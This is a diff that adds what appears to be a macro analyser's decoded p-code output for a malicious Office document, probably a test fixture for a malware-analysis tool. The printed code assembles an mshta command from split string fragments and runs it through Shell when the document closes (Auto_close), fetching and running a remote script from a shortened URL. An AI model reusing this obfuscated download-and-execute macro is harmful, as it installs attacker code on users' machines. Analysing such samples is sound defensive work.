@@ -1,0 +1,30 @@
+PCODE:project                                    , Decode          , project=1 source=ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021
+PCODE:gorcia1                                   , Decode          , compiled_size=1214, body_size=46, lines=5, instructions=4
+PCODE:gorcia1:opopo:0                           , Decompiled      , Function opopo
+PCODE:gorcia1:opopo:2                           , Decompiled      , opopo = "m"
+PCODE:gorcia1:opopo:4                           , Decompiled      , End Function
+PCODE:gorcia1:opopo:2                            , StringValue       , opopo -> "m"
+PCODE:gorcia2                                   , Decode          , compiled_size=1308, body_size=46, lines=4, instructions=5
+PCODE:gorcia2:klijk:0                           , Decompiled      , Function klijk
+PCODE:gorcia2:klijk:2                           , Decompiled      , Shell((kokoko))
+PCODE:gorcia2:klijk:3                           , Decompiled      , End Function
+PCODE:gorcia2:klijk:2                            , HostAction        , Shell((kokoko))
+PCODE:gorcia3                                   , Decode          , compiled_size=1567, body_size=126, lines=4, instructions=10
+PCODE:gorcia3:kokoko:0                          , Decompiled      , Function kokoko
+PCODE:gorcia3:kokoko:2                          , Decompiled      , kokoko = (((opopo + mksmdas) + jdsakdaw) + "ta http://%20%20@j.mp/asdakdxassddodkasodkaos")
+PCODE:gorcia3:kokoko:3                          , Decompiled      , End Function
+PCODE:gorcia4                                   , Decode          , compiled_size=1214, body_size=46, lines=5, instructions=4
+PCODE:gorcia4:mksmdas:0                         , Decompiled      , Function mksmdas
+PCODE:gorcia4:mksmdas:2                         , Decompiled      , mksmdas = "s"
+PCODE:gorcia4:mksmdas:4                         , Decompiled      , End Function
+PCODE:gorcia4:mksmdas:2                          , StringValue       , mksmdas -> "s"
+PCODE:gorcia5                                   , Decode          , compiled_size=1226, body_size=46, lines=6, instructions=4
+PCODE:gorcia5:jdsakdaw:0                        , Decompiled      , Function jdsakdaw
+PCODE:gorcia5:jdsakdaw:2                        , Decompiled      , jdsakdaw = "h"
+PCODE:gorcia5:jdsakdaw:4                        , Decompiled      , End Function
+PCODE:gorcia5:jdsakdaw:2                         , StringValue       , jdsakdaw -> "h"
+PCODE:Morgan                                    , Decode          , compiled_size=1189, body_size=38, lines=3, instructions=3
+PCODE:Morgan:Auto_close:0                       , Decompiled      , Sub Auto_close
+PCODE:Morgan:Auto_close:1                       , Decompiled      , klijk()
+PCODE:Morgan:Auto_close:2                       , Decompiled      , End Sub
+PCODE:Morgan:Auto_close:1                        , PartialEvaluation , klijk()
